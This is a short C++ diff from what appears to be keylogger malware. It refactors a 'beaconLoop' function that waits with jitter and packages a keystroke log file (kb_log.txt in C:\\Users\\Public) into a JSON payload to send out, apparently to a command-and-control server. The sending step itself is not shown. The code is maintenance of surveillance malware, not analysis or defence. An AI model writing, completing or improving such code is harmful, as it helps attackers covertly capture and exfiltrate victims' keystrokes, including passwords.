@@ -2,7 +2,7 @@
 
 using json = nlohmann::json;
 
-std::string txt2json(wchar_t* txtPath) {
+std::string txt2json(std::string txtPath) {
     std::ifstream inpFile(txtPath);
     if (!inpFile.is_open()) {
         std::cerr << "Failed to open file" << std::endl;
@@ -108,7 +108,7 @@ void beaconLoop(std::string logPath) {
         for (int i = 0; i < jitter; i++) {
             std::this_thread::sleep_for(std::chrono::milliseconds(100));
         }
-        std::string payloadToSend = txt2json(L"C:\\Users\\Public\\kb_log.txt");
+        std::string payloadToSend = txt2json(logPath);
         /*
         std::string debugPayload = R"(
             {
